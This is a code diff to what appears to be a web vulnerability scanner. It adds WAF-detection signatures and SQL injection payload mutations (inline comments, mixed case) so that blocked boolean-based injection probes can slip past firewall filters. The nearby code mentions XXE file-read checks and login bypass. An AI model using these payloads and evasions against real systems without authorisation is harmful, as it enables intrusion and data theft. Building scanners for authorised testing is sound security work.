@@ -853,6 +853,29 @@ _NOSQL_ERRORS = re.compile(
 _CSRF_TOKEN_FIELD = re.compile(
     r"csrf|xsrf|_token\b|authenticity_token|__requestverificationtoken|nonce|anti.?forgery|"
     r"csrfmiddlewaretoken|_csrf|form_key|synchronizer", re.IGNORECASE)
+# WAF/block page signatures (in addition to _BLOCK_STATUS) — used to decide when to retry a
+# payload with an evasion encoding.
+_WAF_SIG = re.compile(r"access denied|request (?:blocked|rejected|unsuccessful)|mod_security|modsecurity|"
+                      r"web application firewall|attention required|cloudflare|incapsula|"
+                      r"akamai|not acceptable|blocked by|malicious|suspicious activity", re.IGNORECASE)
+
+
+def _sql_comment(s: str) -> str:
+    # replace spaces with SQL inline comments — survives transport encoding and evades naive
+    # "keyword + space" WAF signatures ( ' OR 1=1  ->  '/**/OR/**/1=1 ).
+    return s.replace(" ", "/**/")
+
+
+def _mixcase(s: str) -> str:
+    # toggle case of letters — evades case-sensitive keyword blocklists (UNION -> UnIoN).
+    return "".join(c.upper() if i % 2 else c.lower() for i, c in enumerate(s))
+
+
+# payload MUTATIONS tried, in order, when the raw payload is WAF-blocked. These mutate the SQL text
+# itself (not transport encoding, which mutate() already applies to query/body values), so they
+# actually reach the database parser while dodging keyword/space signatures.
+_EVASIONS = (("inline-comment", _sql_comment), ("mixed-case", _mixcase),
+             ("comment+case", lambda s: _mixcase(_sql_comment(s))))
 # XXE in-band proof: a local file read via an external entity that surfaces in the response.
 _XXE_FILE_RE = re.compile(r"root:.*?:0:0:|daemon:.*?:/usr/sbin|\[fonts\]|\[extensions\]|"
                           r"for 16-bit app support|\[boot loader\]", re.IGNORECASE)
@@ -887,6 +910,10 @@ class ActiveAuditor:
     def _canary(self) -> str:
         self._n += 1
         return f"zqxj{self._n}z"
+
+    def _blocked(self, r) -> bool:
+        """A response that looks WAF/block-page rejected (status or body signature)."""
+        return (not getattr(r, "status", 0)) or (r.status in _BLOCK_STATUS) or bool(_WAF_SIG.search(r.text or ""))
 
     def _is_auth_point(self, ip: InsertionPoint) -> bool:
         """Only probe OR-based login bypass on a plausible AUTH form: a body field whose name looks
@@ -931,20 +958,40 @@ class ActiveAuditor:
                             "quote-diff", 0.85, verified=True)]
         # boolean-based (numeric + string contexts)
         if base.status and ip.kind in self.HEAVY_KINDS:
-            for t_suf, f_suf in ((" AND 1=1", " AND 1=2"),
-                                 ("' AND '1'='1", "' AND '1'='2"),
-                                 ("\" AND \"1\"=\"1", "\" AND \"1\"=\"2")):
-                rt = await self.client.send(ip.mutate(ip.original + t_suf))
-                rf = await self.client.send(ip.mutate(ip.original + f_suf))
+            def _bool_hit(rt, rf, t_suf, f_suf, tech):
                 if not (rt.status and rf.status):
-                    continue
+                    return None
                 st, sf = _volatile_stripped_len(rt.text), _volatile_stripped_len(rf.text)
                 if (rt.status == base.status and _close(st, base_sig)
                         and not _close(st, sf) and abs(st - sf) > max(48, 0.03 * max(st, sf, 1))):
-                    return [WebFinding("sqli", "high", ip.base.url, ip.name,
-                            f"boolean-diff: TRUE({t_suf})~baseline(sig={st}~{base_sig}) but "
+                    return WebFinding("sqli", "high", ip.base.url, ip.name,
+                            f"{tech}: TRUE({t_suf})~baseline(sig={st}~{base_sig}) but "
                             f"FALSE({f_suf}) differs (sig={sf}). Injectable.",
-                            "boolean-based", 0.85, verified=True)]
+                            tech, 0.85, verified=True)
+                return None
+            _pairs = ((" AND 1=1", " AND 1=2"),
+                      ("' AND '1'='1", "' AND '1'='2"),
+                      ("\" AND \"1\"=\"1", "\" AND \"1\"=\"2"))
+            bool_blocked = False
+            for t_suf, f_suf in _pairs:
+                rt = await self.client.send(ip.mutate(ip.original + t_suf))
+                rf = await self.client.send(ip.mutate(ip.original + f_suf))
+                if self._blocked(rt) or self._blocked(rf):
+                    bool_blocked = True
+                hit = _bool_hit(rt, rf, t_suf, f_suf, "boolean-based")
+                if hit:
+                    return [hit]
+            # WAF-evasion fallback (additive — only when a raw boolean probe was BLOCKED, so it never
+            # changes the verdict above): retry with SQL-comment / case mutations that dodge naive
+            # keyword+space WAF signatures while still reaching the DB parser.
+            if bool_blocked:
+                for enc_name, mut in _EVASIONS:
+                    for t_suf, f_suf in _pairs:
+                        rt = await self.client.send(ip.mutate(ip.original + mut(t_suf)))
+                        rf = await self.client.send(ip.mutate(ip.original + mut(f_suf)))
+                        hit = _bool_hit(rt, rf, mut(t_suf), mut(f_suf), f"boolean-based/{enc_name}")
+                        if hit:
+                            return [hit]
         # login-bypass (OR-based): AND-boolean/quote-diff MISS auth forms because both a true and a
         # false test still FAIL the login and return the same page. An OR-injection that actually
         # AUTHENTICATES yields a redirect / new Set-Cookie / different page vs a deliberately-bad
